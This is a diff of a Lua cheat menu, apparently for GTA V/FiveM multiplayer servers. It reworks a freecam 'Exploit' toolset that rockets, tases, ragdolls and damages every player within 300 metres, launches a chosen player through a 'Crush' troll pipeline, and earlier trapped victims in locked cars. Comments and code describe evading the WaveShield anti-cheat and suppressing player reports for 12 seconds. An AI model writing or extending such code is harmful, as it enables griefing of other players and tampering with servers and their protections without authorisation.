@@ -40973,7 +40930,6 @@ FA.speedLabel = "NORMAL"
 FA.fov = C.CAM_FOV
 FA.range = C.LISTEN_MAX
 FA.action = 1
-FA.targetMode = "manual"
 FA.scroll = 0
 FA.carPos = nil
 FA.carAt = 0
@@ -41012,9 +40968,12 @@ FA.tow = 0
 FA.towReq = 0
 FA.seatVeh = 0
 FA.dance = nil
-    FA.holdSuppressUntil = 0
-    FA.recallAt = 0
-    FA.alphaPed = 0
+FA.holdSuppressUntil = 0
+FA.recallAt = 0
+FA.crushSid = nil
+FA.crushPrev = nil
+FA.crushPrevSet = false
+FA.alphaPed = 0
 FA.alphaOwn = false
 FA.alphaAt = 0
 FA.heldPed = 0
@@ -41034,17 +40993,6 @@ FA.hooks = {}
 FA.hookFov = false
 FA.onChange = nil
 FA.onFovChange = nil
--- Vehicle Lock: the mechanic holds the driver seat while the option is on, so
--- every door write below is a real state change. See H.maintainVehicleLock.
-FA.vehLock = false
-FA.vehLockVeh = 0
-FA.vehLockHover = 0
-FA.vehLockHoverAt = 0
-FA.vehLockBusy = false
-FA.vehLockReqAt = 0
-FA.vehLockNext = 0
-FA.vehLockFailVeh = 0
-FA.vehLockFailAt = 0
 
 H.susano = function()
     local api = rawget(_G, "Susano")
@@ -41889,6 +41837,7 @@ H.startNative = function(ped, policy)
     FA.declared = false
     FA.rendered = true
     FA.didWork = true
+    FA.vehicleOnly = policy.electron
     FA.x, FA.y, FA.z = pos.x, pos.y, pos.z
     FA.pitch, FA.yaw = rot.x, rot.z
 
@@ -42061,6 +42010,7 @@ H.startScript = function(ped, policy)
     FA.declared = false
     FA.rendered = false
     FA.didWork = false
+    FA.vehicleOnly = policy.electron
 
     local host = nil
     if #policy.waveNames > 0 then host = H.injectionHost(policy.waveNames) end
@@ -42474,26 +42424,6 @@ H.cycleModel = function(delta)
     H.toast(string.upper(kind) .. ": " .. H.modelName(kind))
 end
 
--- One shared Manual/Automatic mode for the combat rows. Up selects Manual,
--- Down selects Automatic; the HUD prints the active mode above the carousel.
--- Manual keeps the single-target click; Automatic runs the same effect over
--- every active player in ACTION_RANGE around the camera.
-H.selectedAction = function()
-    return D.actions[FA.action]
-end
-
-H.isModeAction = function()
-    local action = H.selectedAction()
-    return action ~= nil and action.mode == true
-end
-
-H.setTargetMode = function(mode)
-    FA.targetMode = (mode == "automatic") and "automatic" or "manual"
-    H.toast(FA.targetMode == "automatic" and "Mode: Automatic (all players)"
-        or "Mode: Manual (aimed target)")
-    return FA.targetMode
-end
-
 -- ---------------------------------------------------------------------------
 -- TARGET PICKING
 -- ---------------------------------------------------------------------------
@@ -42822,66 +42752,6 @@ H.pickVehicle = function()
     return 0
 end
 
--- Shoot Vehicles target. The ray's vehicle wins; otherwise the closest
--- existing vehicle around the hit point; otherwise the closest existing
--- vehicle around the camera; otherwise the closest one around the operator's
--- body anchor (the camera can be flown far from the body, and the operator
--- still means the cars around themselves). The body's own car is never a
--- candidate. Nothing here constructs an entity: an empty result means the
--- action has nothing to fire and must not spawn a fallback.
-H.pickShootVehicle = function(aim)
-    local ownVeh = 0
-    if type(GetVehiclePedIsIn) == "function" then
-        local ok, value = pcall(GetVehiclePedIsIn, PlayerPedId(), false)
-        if ok and type(value) == "number" then ownVeh = value end
-    end
-    if ownVeh == 0 then ownVeh = FA.bodyVeh end
-
-    local function isVehicle(entity)
-        if entity == 0 or entity == ownVeh or not DoesEntityExist(entity) then
-            return false
-        end
-        if type(GetEntityType) ~= "function" then return true end
-        local ok, kind = pcall(GetEntityType, entity)
-        return ok and kind == 2
-    end
-
-    local aimed = FA.aimEntity
-    if FA.aimHit == true and isVehicle(aimed) then return aimed end
-
-    if type(GetGamePool) ~= "function" then return 0 end
-    local okPool, list = pcall(GetGamePool, "CVehicle")
-    if not okPool or type(list) ~= "table" then return 0 end
-
-    local nearAim, nearAimD = 0, C.SHOOT_AIM_RADIUS
-    local nearCam, nearCamD = 0, C.SHOOT_CAM_RADIUS
-    local nearBody, nearBodyD = 0, C.SHOOT_CAM_RADIUS
-    for i = 1, #list do
-        local veh = list[i]
-        if type(veh) == "number" and isVehicle(veh) then
-            local coords = GetEntityCoords(veh)
-            local dAim = O.distance(aim, coords)
-            if dAim <= nearAimD then
-                nearAim, nearAimD = veh, dAim
-            end
-            local dx, dy, dz = coords.x - FA.x, coords.y - FA.y, coords.z - FA.z
-            local dCam = math.sqrt(dx * dx + dy * dy + dz * dz)
-            if dCam <= nearCamD then
-                nearCam, nearCamD = veh, dCam
-            end
-            local bx, by = coords.x - FA.bodyX, coords.y - FA.bodyY
-            local bz = coords.z - FA.bodyZ
-            local dBody = math.sqrt(bx * bx + by * by + bz * bz)
-            if dBody <= nearBodyD then
-                nearBody, nearBodyD = veh, dBody
-            end
-        end
-    end
-    if nearAim ~= 0 then return nearAim end
-    if nearCam ~= 0 then return nearCam end
-    return nearBody
-end
-
 H.pickNearestPedTo = function(coords, maxRange)
     local best, bestD = 0, (maxRange or 200.0) + 1.0
     local me = PlayerPedId()
@@ -43134,6 +43004,26 @@ H.recallBody = function(ped)
     return true
 end
 
+-- Launch Player borrows the menu selection for the exact Crush pipeline. The
+-- borrow is returned on stop, but only while the selection is still the id the
+-- freecam set; an operator who picked another target in the meantime keeps it.
+H.restoreCrushTarget = function()
+    local sid = FA.crushSid
+    if sid == nil then return end
+    FA.crushSid = nil
+    local borrowed = FA.crushPrevSet
+    local prev = FA.crushPrev
+    FA.crushPrevSet = false
+    FA.crushPrev = nil
+    if not borrowed or type(Menu) ~= "table" then return end
+    if tonumber(Menu.SelectedPlayer) ~= sid then return end
+    if type(Menu.__vgdSetSelectedPlayer) == "function" then
+        pcall(Menu.__vgdSetSelectedPlayer, prev, "freecam launch end")
+    else
+        Menu.SelectedPlayer = prev
+    end
+end
+
 -- Vehicle effects run on the seat, always. No request-control event, no event
 -- fallback: take the driver seat, run the direct effect, put the body back.
 -- The 120 ms after the effect gives the last owned write one replication pass
@@ -43246,25 +43136,6 @@ H.ragdoll = function(target)
     return pcall(api.RequestRagdoll, guid)
 end
 
--- Punch. The old path attributed 99 damage to WEAPON_RUN_OVER_BY_CAR: a
--- vehicle damage event with no knock-down, which the receiving side can drop
--- without any visible result. The punch now uses the two levers that do land:
--- the synced ragdoll request (the same primitive Fall uses) for the visible
--- hit, and one unarmed damage event with the documented default flags for the
--- impact. No local-only force, coordinate or task write is added.
-H.punch = function(target)
-    if not target or target == 0 or not DoesEntityExist(target) then return false end
-    local coords = GetEntityCoords(target)
-    H.ragdoll(target)
-    local api = H.susano()
-    if api and type(api.SendNetworkDamage) == "function" then
-        local hash = GetHashKey("WEAPON_UNARMED")
-        pcall(api.SendNetworkDamage, PlayerPedId(), target,
-            coords.x, coords.y, coords.z + 0.2, 99.0, hash, 522)
-    end
-    return true
-end
-
 H.toss = function(target)
     H.ragdoll(target)
     pcall(ApplyForceToEntity, target, 4, 0.0, 0.0, 10.0,
@@ -43279,17 +43150,6 @@ H.damageAll = function(damage, weaponName, flags, range, origin)
             H.wait(5)
         end)
         H.toast("Action sent")
-    end)
-end
-
-H.punchAll = function(range, origin)
-    H.job(function(gen)
-        H.forEachPlayer(origin, range, function(ped)
-            if not H.alive(gen) then return end
-            H.punch(ped)
-            H.wait(5)
-        end)
-        H.toast("Punch sent")
     end)
 end
 
@@ -43643,43 +43503,19 @@ H.launchVehicle = function(veh)
         end)
 end
 
--- Shoot Vehicles: the chassis is fired from its own spot toward the point
--- the operator is aiming at, on a ballistic arc, while the seat owns it.
--- There is no position write and no spawn: a crosshair that lands on the car
--- itself continues along the view line instead of collapsing the arc into
--- the camera, and the camera is never written anywhere in this path. The
--- velocity is integrated by the engine with normal gravity; a very short
--- shot keeps the minimum speed and flight so the arc still reads as a shot.
-H.shootExistingVehicle = function(veh, aim)
+H.shootExistingVehicle = function(veh)
+    local dir = O.rotToDir({ x = FA.pitch, y = 0.0, z = FA.yaw })
     H.vehicleEffect(veh,
         function(v)
-            if not DoesEntityExist(v) then return end
-            local pos = GetEntityCoords(v)
-            local tx, ty, tz = aim.x, aim.y, aim.z
-            local dx, dy = tx - pos.x, ty - pos.y
-            local flat = math.sqrt(dx * dx + dy * dy)
-            if flat < C.SHOOT_MIN_FLAT then
-                -- The crosshair is on the car itself: fire along the view
-                -- ray, out past it. A zero-range arc would push the chassis
-                -- back into the camera instead of shooting it.
-                local dir = O.rotToDir({ x = FA.pitch, y = 0.0, z = FA.yaw })
-                tx = pos.x + dir.x * C.SHOOT_RAY_RANGE
-                ty = pos.y + dir.y * C.SHOOT_RAY_RANGE
-                tz = pos.z + dir.z * C.SHOOT_RAY_RANGE
-                dx, dy = tx - pos.x, ty - pos.y
-                flat = math.sqrt(dx * dx + dy * dy)
-                if flat < C.SHOOT_MIN_FLAT then flat = C.SHOOT_MIN_FLAT end
-            end
-            local speed = flat
-            if speed < C.SHOOT_SPEED_MIN then speed = C.SHOOT_SPEED_MIN end
-            if speed > C.SHOOT_SPEED_MAX then speed = C.SHOOT_SPEED_MAX end
-            local flight = flat / speed
-            if flight < C.SHOOT_MIN_FLIGHT then flight = C.SHOOT_MIN_FLIGHT end
-            local vz = (tz - pos.z) / flight + 0.5 * C.SHOOT_GRAVITY * flight
-            if vz < C.SHOOT_VZ_MIN then vz = C.SHOOT_VZ_MIN end
-            if vz > C.SHOOT_VZ_MAX then vz = C.SHOOT_VZ_MAX end
-            pcall(SetEntityVelocity, v,
-                (tx - pos.x) / flight, (ty - pos.y) / flight, vz)
+            H.declareTeleport()
+            pcall(FreezeEntityPosition, v, false)
+            pcall(SetEntityCoordsNoOffset,
+                v, FA.x + dir.x * 5.0, FA.y + dir.y * 5.0, FA.z + 1.0,
+                false, false, false)
+            pcall(SetEntityRotation, v, 0.0, 0.0, FA.yaw, 2, true)
+            pcall(ApplyForceToEntity, v, 1,
+                dir.x * 190.0, dir.y * 190.0, dir.z * 190.0 + 10.0,
+                0.0, 0.0, 0.0, 0, false, true, true, false, true)
             H.toast("Vehicle fired")
         end)
 end
@@ -43739,160 +43575,6 @@ H.clearTow = function()
     if linked then H.endDance() end
 end
 
--- ---------------------------------------------------------------------------
--- VEHICLE LOCK - THE SEAT IS THE PERMISSION
--- ---------------------------------------------------------------------------
--- The retired Car Prison row wrote SetVehicleDoorsLocked from a bare control
--- request; WaveShield V4 filters that RPC (sv_filterRequestControl=4), so the
--- write never replicated. The accepted ownership path on this build is the
--- seat itself (see OWNERSHIP above): the body takes the driver seat, the
--- client becomes the vehicle's simulation owner, and every door write that
--- follows is real vehicle state.
---
--- What the option does while Freecam is live:
---   * the vehicle under the crosshair is anchored: the operator's held body
---     takes its driver seat, no request-control event needed;
---   * the doors are locked for players and slammed instantly every pass, so a
---     door opened before the anchor landed is shut before the victim reaches
---     the handle, and one opened after it is refused outright;
---   * the refresh writes on change (lock status) or on the 150 ms cadence, so
---     the synced value stays one stable lock, not a flap;
---   * an occupied seat is never taken over here: ejecting a driver is Steal's
---     job, not the lock's. The lock denies re-entry, it does not carjack.
--- Leaving the option, the freecam, or aiming at another car releases the
--- anchor; the lock state stays on the car, which is the "perma" in the row.
-local VEH_LOCK_STATUS = 2
-local VEH_LOCK_MS = 150
-local VEH_LOCK_DWELL_MS = 150
-local VEH_LOCK_REQ_MS = 1000
-local VEH_LOCK_FAIL_MS = 1500
-
-H.applyVehicleLock = function(veh)
-    pcall(SetVehicleDoorsLocked, veh, VEH_LOCK_STATUS)
-    pcall(SetVehicleDoorsLockedForAllPlayers, veh, true)
-    pcall(SetVehicleDoorsShut, veh, true)
-end
-
-H.releaseVehicleLock = function()
-    local veh = FA.vehLockVeh
-    FA.vehLockVeh = 0
-    FA.vehLockHover = 0
-    FA.vehLockHoverAt = 0
-    FA.vehLockReqAt = 0
-    FA.vehLockNext = 0
-    if veh ~= 0 and FA.seatVeh == veh then
-        pcall(H.endDance)
-    end
-end
-
-H.anchorVehicleLock = function(veh)
-    if FA.vehLockBusy then return end
-    FA.vehLockBusy = true
-    local started = H.job(function(gen)
-        local okJob, err = pcall(function()
-            if not H.alive(gen) or not FA.vehLock then return end
-            if not DoesEntityExist(veh) then return end
-            if FA.seatVeh ~= 0 and FA.seatVeh ~= veh then return end
-            local ped = PlayerPedId()
-            local driver = 0
-            if type(GetPedInVehicleSeat) == "function" then
-                local okSeat, value = pcall(GetPedInVehicleSeat, veh, -1)
-                if okSeat and type(value) == "number" then driver = value end
-            end
-            if driver ~= 0 and driver ~= ped then
-                -- The seat is taken: the lock denies re-entry, it does not
-                -- eject a driver. Steal is the action that does that.
-                FA.vehLockFailVeh = veh
-                FA.vehLockFailAt = O.now() + VEH_LOCK_FAIL_MS
-                if H.alive(gen) then H.toast("Vehicle Occupied") end
-                return
-            end
-            if not H.beginDance(veh, gen) then
-                FA.vehLockFailVeh = veh
-                FA.vehLockFailAt = O.now() + VEH_LOCK_FAIL_MS
-                if H.alive(gen) then H.toast("Vehicle Lock Failed") end
-                return
-            end
-            if not H.alive(gen) or not FA.vehLock or FA.seatVeh ~= veh then
-                if FA.seatVeh == veh then pcall(H.endDance) end
-                return
-            end
-            FA.vehLockVeh = veh
-            FA.vehLockReqAt = 0
-            -- The anchor write below is this cadence window's refresh: prime
-            -- the clock so the very next tick does not rewrite a fresh lock.
-            FA.vehLockNext = O.now() + VEH_LOCK_MS
-            H.applyVehicleLock(veh)
-            H.toast("Vehicle Locked")
-        end)
-        FA.vehLockBusy = false
-        if not okJob then H.emit("vehicle lock: %s", tostring(err)) end
-    end)
-    if not started then FA.vehLockBusy = false end
-end
-
-H.maintainVehicleLock = function(now)
-    if not FA.vehLock then
-        if FA.vehLockVeh ~= 0 then pcall(H.releaseVehicleLock) end
-        return
-    end
-    if not FA.active or FA.pending then return end
-
-    local veh = FA.vehLockVeh
-    if veh ~= 0 then
-        if not DoesEntityExist(veh) then
-            pcall(H.releaseVehicleLock)
-        elseif FA.seatVeh ~= veh then
-            -- Another seated action (Steal, Tow, an effect) took the body:
-            -- this anchor is gone, and the state it wrote stays on the car.
-            FA.vehLockVeh = 0
-            FA.vehLockHover = 0
-            FA.vehLockHoverAt = 0
-        else
-            if not H.hasControl(veh) and now >= FA.vehLockReqAt then
-                FA.vehLockReqAt = now + VEH_LOCK_REQ_MS
-                pcall(NetworkRequestControlOfEntity, veh)
-            end
-            local okStatus, status = pcall(GetVehicleDoorLockStatus, veh)
-            if not okStatus or status ~= VEH_LOCK_STATUS or now >= FA.vehLockNext then
-                H.applyVehicleLock(veh)
-                FA.vehLockNext = now + VEH_LOCK_MS
-            end
-        end
-    end
-
-    -- One held seat is the limit; the acquire pass runs only when the body is
-    -- free. The previous car keeps the lock state it was given.
-    if FA.seatVeh ~= 0 then return end
-    if FA.actionsDisabled then return end
-    if not FA.aimHit then
-        FA.vehLockHover = 0
-        FA.vehLockHoverAt = 0
-        return
-    end
-    local candidate = 0
-    if type(GetClosestVehicle) == "function" then
-        local ok, value = pcall(GetClosestVehicle,
-            FA.aimX, FA.aimY, FA.aimZ, 4.0, 0, 70)
-        if ok and type(value) == "number" then candidate = value end
-    end
-    if candidate == 0 then
-        FA.vehLockHover = 0
-        FA.vehLockHoverAt = 0
-        return
-    end
-    local baseline = (type(FA.dance) == "table" and FA.dance.veh) or FA.bodyVeh
-    if baseline ~= 0 and candidate == baseline then return end
-    if FA.vehLockFailVeh == candidate and now < FA.vehLockFailAt then return end
-    if FA.vehLockHover ~= candidate then
-        FA.vehLockHover = candidate
-        FA.vehLockHoverAt = now
-        return
-    end
-    if now - FA.vehLockHoverAt < VEH_LOCK_DWELL_MS then return end
-    H.anchorVehicleLock(candidate)
-end
-
 H.teleportBody = function()
     local aim = H.rayAim()
     local z = aim.z
@@ -43923,11 +43605,12 @@ end
 -- not as the final row.
 D.actions = {
     { id = "teleport",      label = "Teleport",                 group = "movement",  target = "aim" },
-    { id = "punch",         label = "Punch",                    group = "player",    target = "player", mode = true },
-    { id = "tazer",         label = "Tazer",                    group = "player",    target = "player", mode = true },
-    { id = "fall",          label = "Fall",                     group = "player",    target = "player", mode = true },
+    { id = "rocket_everyone", label = "Rocket in Everyone",     group = "player",    target = "none", range = 300.0 },
+    { id = "punch_all",     label = "Punch All Players",        group = "player",    target = "none", range = 300.0 },
+    { id = "tazer_all",     label = "Tazer All Players",        group = "player",    target = "none", range = 300.0 },
+    { id = "fall_all",      label = "Fall All Players",         group = "player",    target = "none", range = 300.0 },
     { id = "shoot",         label = "Shoot",                    group = "projectile", target = "aim" },
-    { id = "rocket",        label = "Rocket",                   group = "projectile", target = "aim", mode = true },
+    { id = "rocket_shoot",  label = "Rocket Shoot",             group = "projectile", target = "aim" },
     { id = "explode_veh",   label = "Explode Vehicle",          group = "vehicle",   target = "vehicle" },
     { id = "delete_veh",    label = "Delete Vehicle",           group = "vehicle",   target = "vehicle" },
     { id = "launch_veh",    label = "Launch Vehicle",           group = "vehicle",   target = "vehicle" },
@@ -43938,7 +43621,10 @@ D.actions = {
     { id = "wheels",        label = "Remove Vehicle Wheels",    group = "vehicle",   target = "vehicle" },
     { id = "disable_p1",    label = "Disable vehicle P1",       group = "vehicle",   target = "vehicle" },
     { id = "shoot_vehicles", label = "Shoot Vehicles",          group = "vehicle",   target = "vehicle" },
+    { id = "punch_player",  label = "Punch Player",             group = "player",    target = "player" },
+    { id = "tazer_player",  label = "Tazer Player",             group = "player",    target = "player" },
     { id = "limbar_player", label = "Limbar Player",            group = "player",    target = "player" },
+    { id = "fall_player",   label = "Fall Player",              group = "player",    target = "player" },
     { id = "launch_player", label = "Launch Player",            group = "player",    target = "player" },
     { id = "grenade",       label = "Drop Grenade",             group = "projectile", target = "aim" },
     { id = "c4",            label = "Drop C4",                  group = "projectile", target = "aim" },
@@ -44000,54 +43686,77 @@ D.run.teleport = function()
     H.teleportBody()
 end
 
-D.run.fall = function()
-    if FA.targetMode == "automatic" then
-        H.ragdollAll(C.ACTION_RANGE, H.origin())
-        return
-    end
+D.run.fall_player = function()
     local ped = H.requirePlayer()
     if not ped then return end
     H.ragdoll(ped)
     H.toast("Player dropped")
 end
 
--- Launch Player: the exact Online > Troll > Glitch Player mechanism, aimed.
--- The launch is a physical attachment: the operator's body is teleported to
--- the target, attached with a 150 X constraint fifteen times and detached, and
--- the solver carries the remote ped through the constraint before the detach.
--- A local velocity or force write on a ped the server owns is discarded on
--- replication; the attach pair is simulated on this client, which is what
--- actually sends the target. The shared LF.LaunchTargetPed hides and restores
--- the body and declares the teleport; the freecam stands its body hold down
--- for the loop and schedules the recall. The camera never moves.
+-- Launch Player: the Online > Troll "Crush Player" pipeline, aimed.
+-- The base row is the one the operator runs every day, so the freecam does not
+-- reimplement it. The clicked player goes through the one selection entry
+-- point, the 12 s report choke is opened (the same LFArmBlockAC call the row
+-- makes) and the exact Menu.ActionCrush runs. The base Crush sandbox seats the
+-- operator's body in every car it drops, so the freecam body hold stands down
+-- for the action window and pulls the body back when it closes. The selection
+-- is borrowed and given back on stop.
 D.run.launch_player = function()
-    local launcher = type(Menu) == "table" and Menu.__vgdLaunchPed or nil
-    if type(launcher) ~= "function" then
+    if type(Menu) ~= "table" or type(Menu.ActionCrush) ~= "function" then
         H.toast("Launch unavailable")
         return
     end
     local ped = H.requirePlayer()
     if not ped then return end
+    local player = H.playerForPed(ped)
+    if not player then
+        H.toast("Launch: unresolved")
+        return
+    end
+    local sid = GetPlayerServerId(player)
+    if type(sid) ~= "number" or sid <= 0 then
+        H.toast("Launch: unresolved")
+        return
+    end
 
-    local arm = type(Menu) == "table" and Menu.__vgdArmBlockAC or nil
+    local arm = Menu.__vgdArmBlockAC
     if type(arm) == "function" then pcall(arm, 12000) end
+
+    FA.crushSid = sid
+    if not FA.crushPrevSet then
+        FA.crushPrevSet = true
+        FA.crushPrev = Menu.SelectedPlayer
+    end
+    if type(Menu.__vgdSetSelectedPlayer) == "function" then
+        pcall(Menu.__vgdSetSelectedPlayer, sid, "freecam launch")
+    else
+        Menu.SelectedPlayer = sid
+    end
 
     H.releaseHeldPed()
     H.releaseHeldVehicle()
-    -- The launcher teleports the operator's body to the target for the attach
-    -- loop. Stand the body hold down for the full window and pull the body
-    -- back just after the loop; maintainBody re-arms the recall while the
-    -- body keeps being moved.
+    -- The Crush sandbox seats the operator's body in every car it handles for
+    -- as long as its scan runs. Stand the body hold down for the full window
+    -- and schedule the recall just after it; maintainBody re-arms the recall
+    -- while the body keeps being re-seated.
     local launchAt = O.now()
-    FA.holdSuppressUntil = launchAt + 12000
+    FA.holdSuppressUntil = launchAt + 6000
     FA.recallAt = launchAt + 6000
 
-    local ok, started = pcall(launcher, ped)
-    if ok and started ~= false then
+    local started = H.job(function(gen)
+        if not H.alive(gen) then return end
+        local ok = pcall(Menu.ActionCrush)
+        if not H.alive(gen) then return end
+        H.toast(ok and "Launch sent" or "Launch failed")
+    end)
+    if not started then
+        pcall(Menu.ActionCrush)
         H.toast("Launch sent")
-    else
-        H.toast("Launch failed")
     end
+end
+
+D.run.fall_all = function()
+    H.ragdollAll(300.0, H.origin())
 end
 
 D.run.limbar_player = function()
@@ -44057,26 +43766,26 @@ D.run.limbar_player = function()
     H.toast("Player tossed")
 end
 
-D.run.tazer = function()
-    if FA.targetMode == "automatic" then
-        H.damageAll(0, "WEAPON_STUNROD", 0, C.ACTION_RANGE, H.origin())
-        return
-    end
+D.run.tazer_player = function()
     local ped = H.requirePlayer()
     if not ped then return end
     H.damage(ped, 0, "WEAPON_STUNROD", 0)
     H.toast("Tazer sent")
 end
 
-D.run.punch = function()
-    if FA.targetMode == "automatic" then
-        H.punchAll(C.ACTION_RANGE, H.origin())
-        return
-    end
+D.run.tazer_all = function()
+    H.damageAll(0, "WEAPON_STUNROD", 0, 300.0, H.origin())
+end
+
+D.run.punch_player = function()
     local ped = H.requirePlayer()
     if not ped then return end
-    H.punch(ped)
+    H.damage(ped, 99, "WEAPON_RUN_OVER_BY_CAR", 522)
     H.toast("Punch sent")
+end
+
+D.run.punch_all = function()
+    H.damageAll(99, "WEAPON_RUN_OVER_BY_CAR", 522, 300.0, H.origin())
 end
 
 D.run.fight_party = function()
@@ -44179,12 +43888,12 @@ D.run.shoot = function()
     H.projectileAtAim("WEAPON_CARBINERIFLE", 100, true, true)
 end
 
-D.run.rocket = function()
-    if FA.targetMode == "automatic" then
-        H.projectileAll("WEAPON_PASSENGER_ROCKET", 1000, C.ACTION_RANGE, H.origin(), true)
-        return
-    end
+D.run.rocket_shoot = function()
     H.projectileAtAim("WEAPON_RPG", 1000, false, true)
+end
+
+D.run.rocket_everyone = function()
+    H.projectileAll("WEAPON_PASSENGER_ROCKET", 1000, 300.0, H.origin(), true)
 end
 
 D.run.grenade = function()
@@ -44266,13 +43975,9 @@ D.run.launch_veh = function()
 end
 
 D.run.shoot_vehicles = function()
-    local aim = H.rayAim()
-    local veh = H.pickShootVehicle(aim)
-    if not veh or veh == 0 or not DoesEntityExist(veh) then
-        H.toast("No vehicle around")
-        return
-    end
-    H.shootExistingVehicle(veh, aim)
+    local veh = H.requireVehicle()
+    if not veh then return end
+    H.shootExistingVehicle(veh)
 end
 
 D.run.heli_rain = function()
@@ -44405,6 +44110,11 @@ FA.arm = function()
     end
 
     local policy = H.guardPolicy()
+    if policy.electron and not O.Ctx.inVehicle then
+        H.emit("refused: this guard only allows a camera in a vehicle")
+        H.notice("Vehicle Required", 3000)
+        return false
+    end
 
     H.syncMenu()
 
@@ -44434,14 +44144,9 @@ FA.arm = function()
     FA.dance = nil
     FA.holdSuppressUntil = 0
     FA.recallAt = 0
-    FA.vehLockVeh = 0
-    FA.vehLockHover = 0
-    FA.vehLockHoverAt = 0
-    FA.vehLockBusy = false
-    FA.vehLockReqAt = 0
-    FA.vehLockNext = 0
-    FA.vehLockFailVeh = 0
-    FA.vehLockFailAt = 0
+    FA.crushSid = nil
+    FA.crushPrev = nil
+    FA.crushPrevSet = false
     FA.tow = 0
     FA.towReq = 0
     if #D.actions > 0 then
@@ -44500,8 +44205,8 @@ FA.arm = function()
     end
 
     H.notify(true)
-    H.emit("armed mode=%s range=%d",
-        tostring(FA.mode), math.floor(FA.range))
+    H.emit("armed mode=%s range=%d vehicleOnly=%s",
+        tostring(FA.mode), math.floor(FA.range), tostring(FA.vehicleOnly))
     return true
 end
 
@@ -44516,12 +44221,10 @@ FA.stop = function(reason)
     end
 
     FA.job = FA.job + 1
-    -- The seat anchor belongs to the lock: return the body to its baseline
-    -- before the rest of the teardown, then forget the transients below.
-    pcall(H.releaseVehicleLock)
     -- Teardown must always reach the state reset below: one native that throws
     -- (a ped or vehicle deleted mid-action, a resource restarting) would
     -- otherwise leave FA.active set and the toggle dead until a reload.
+    pcall(H.restoreCrushTarget)
     pcall(H.clearTow)
     pcall(H.endDance)
     pcall(H.clearListeners)
@@ -44548,6 +44251,7 @@ FA.stop = function(reason)
     FA.rendered = false
     FA.didWork = false
     FA.spent = false
+    FA.vehicleOnly = false
     FA.hoverPed = 0
     FA.hoverVeh = 0
     FA.toastText = nil
@@ -44561,14 +44265,6 @@ FA.stop = function(reason)
     FA.dance = nil
     FA.holdSuppressUntil = 0
     FA.recallAt = 0
-    FA.vehLockVeh = 0
-    FA.vehLockHover = 0
-    FA.vehLockHoverAt = 0
-    FA.vehLockBusy = false
-    FA.vehLockReqAt = 0
-    FA.vehLockNext = 0
-    FA.vehLockFailVeh = 0
-    FA.vehLockFailAt = 0
 
     H.setIntent(false)
 
@@ -44619,29 +44315,6 @@ H.syncSliderRow = function(name, value)
     end
 end
 
--- The toggle twin of the slider mirror: Vehicle Lock lives on both freecam
--- surfaces, and the off-key path (F6/X, Exit Freecam) writes the state once.
-H.syncToggleRow = function(name, value)
-    if type(Menu) ~= "table" or type(Menu.Categories) ~= "table" then return end
-    for i = 1, #Menu.Categories do
-        local category = Menu.Categories[i]
-        if type(category) == "table" and type(category.tabs) == "table" then
-            for j = 1, #category.tabs do
-                local tab = category.tabs[j]
-                if type(tab) == "table" and type(tab.items) == "table" then
-                    for k = 1, #tab.items do
-                        local item = tab.items[k]
-                        if type(item) == "table" and item.name == name
-                            and item.type == "toggle" then
-                            item.value = value == true
-                        end
-                    end
-                end
-            end
-        end
-    end
-end
-
 FA.setSpeed = function(value)
     if type(value) ~= "number" then return FA.speed end
     FA.speed = math.max(C.SPEED_MIN, math.min(C.SPEED_MAX, value))
@@ -44662,22 +44335,6 @@ end
 
 FA.getRange = function()
     return FA.range
-end
-
--- Vehicle Lock: arm/disarm the door hold. Disarming returns the body at once;
--- the lock state already written stays on the car by design.
-FA.setVehicleLock = function(value)
-    if type(value) ~= "boolean" then return FA.vehLock == true end
-    if value ~= FA.vehLock then
-        FA.vehLock = value
-        if not value then pcall(H.releaseVehicleLock) end
-    end
-    H.syncToggleRow("Vehicle Lock", FA.vehLock)
-    return FA.vehLock
-end
-
-FA.getVehicleLock = function()
-    return FA.vehLock == true
 end
 
 FA.setFov = function(value)
@@ -44757,10 +44414,10 @@ FA.prevAction = function()
 end
 
 FA.status = function()
-    return ("active=%s pending=%s declared=%s mode=%s speed=%.1f fov=%.1f range=%d listeners=%d action=%d target=%s"):format(
+    return ("active=%s pending=%s declared=%s mode=%s speed=%.1f fov=%.1f range=%d listeners=%d action=%d vehicleOnly=%s"):format(
         tostring(FA.active), tostring(FA.pending), tostring(FA.declared),
         tostring(FA.mode), FA.speed, FA.fov, math.floor(FA.range),
-        H.listenerCount(), FA.action, tostring(FA.targetMode))
+        H.listenerCount(), FA.action, tostring(FA.vehicleOnly))
 end
 
 -- ---------------------------------------------------------------------------
@@ -44868,14 +44525,6 @@ H.render = function(now)
         end
     end
 
-    local selected = D.actions[FA.action]
-    if selected and selected.mode then
-        local automatic = FA.targetMode == "automatic"
-        centered(automatic and "MODE: AUTOMATIC - ALL PLAYERS"
-            or "MODE: MANUAL - AIMED TARGET", centerY - line * 4.6,
-            12.5 * s, automatic and 0.72 or 0.55)
-    end
-
     local noticeStyle = type(Menu) == "table" and Menu.__vgdNotice or nil
     local carded = type(noticeStyle) == "table"
         and type(noticeStyle.push) == "function"
@@ -44963,6 +44612,10 @@ H.tick = function(now, dt)
         FA.stop("operator died")
         return
     end
+    if FA.vehicleOnly and not O.Ctx.inVehicle then
+        FA.stop("left the vehicle")
+        return
+    end
     if FA.mode == "script" and FA.cam ~= 0 and type(DoesCamExist) == "function" then
         local okAlive, alive = pcall(DoesCamExist, FA.cam)
         if okAlive and (alive == false or alive == 0) then
@@ -45029,7 +44682,8 @@ H.tick = function(now, dt)
                 FA.switchFrom = nil
                 FA.fov = C.CAM_FOV
                 local salvaged = H.startNative(PlayerPedId(),
-                    { waveNames = FA.guardNames or {} })
+                    { waveNames = FA.guardNames or {},
+                      electron = FA.vehicleOnly == true })
                 if salvaged then
                     FA.rendered = true
                     H.syncSliderRow("Freecam FOV", FA.fov)
@@ -45077,20 +44731,14 @@ H.tick = function(now, dt)
         if not FA.actionsDisabled then
             H.handleScroll(now)
             if mousePressed then H.useAction() end
-            if upPressed then
-                if H.isModeAction() then H.setTargetMode("manual") else H.cycleModel(1) end
-            end
-            if downPressed then
-                if H.isModeAction() then H.setTargetMode("automatic") else H.cycleModel(-1) end
-            end
+            if upPressed then H.cycleModel(1) end
+            if downPressed then H.cycleModel(-1) end
         end
     else
         if FA.mode == "native" then H.setCam(api) else H.setScriptCam() end
     end
 
     H.focus(now)
-
-    H.maintainVehicleLock(now)
 
     if now >= FA.nextListen then
         FA.nextListen = now + O.jitter(C.LISTEN_MS, 0.2)
@@ -52681,21 +52329,14 @@ end
 -- reach surface grouped with the other exploit tools, so the tab is rebuilt
 -- inside Exploit on every load. The free camera lives in the Destroyer >
 -- Exploit tab instead, next to the rest of the camera surface. Reach comes from
